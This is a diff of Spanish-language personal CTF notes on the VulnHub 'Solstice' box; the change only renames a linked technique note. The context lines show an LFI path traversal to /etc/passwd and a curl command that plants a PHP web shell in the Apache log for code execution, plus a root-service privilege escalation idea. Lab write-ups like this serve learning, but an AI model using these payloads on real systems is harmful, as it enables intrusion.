@@ -24,7 +24,7 @@ Muchos puertos; en `:8593` `index.php?book=` es **LFI** → **log poisoning** de
 
 ## Foothold — LFI → log poisoning
 
-> **Técnica:** [[MOC - File inclusion]] · [[LFI a RCE - log poisoning]]
+> **Técnica:** [[MOC - File inclusion]] · [[LFI - de lectura a RCE]]
 >
 > 1. `:8593/index.php?book=../../../../etc/passwd` → **LFI**.
 > 2. **Log poisoning:** `curl -A "<?php system(\$_GET['cmd']);?>" http://.../` envenena `access.log`; luego `?book=.../var/log/apache2/access.log&cmd=...` ejecuta.
@@ -45,7 +45,7 @@ Muchos puertos; en `:8593` `index.php?book=` es **LFI** → **log poisoning** de
 
 ## Qué me llevo
 
-- [ ] Técnicas que alimenta este box → [[LFI a RCE - log poisoning]] · [[Servicio interno corrido por root - archivo escribible]] (`probado:` → fecha real **solo si lo corrí**, `contexto: vulnhub-solstice`)
+- [ ] Técnicas que alimenta este box → [[LFI - de lectura a RCE]] · [[Servicio interno corrido por root - archivo escribible]] (`probado:` → fecha real **solo si lo corrí**, `contexto: vulnhub-solstice`)
 - [ ] Candidato a zettel: **servicio corrido por root cuyo archivo servido es escribible** — escribís código en el `index.php`/script que root ejecuta y lo disparás por el puerto interno. Enlace naranja arriba.
 - [ ] Candidato a fila de matriz (`[[Enumeración de privesc Linux - matriz de referencia]]`): **enum de servicios internos** (`netstat`+`ps`) para hallar procesos de root en loopback.
 
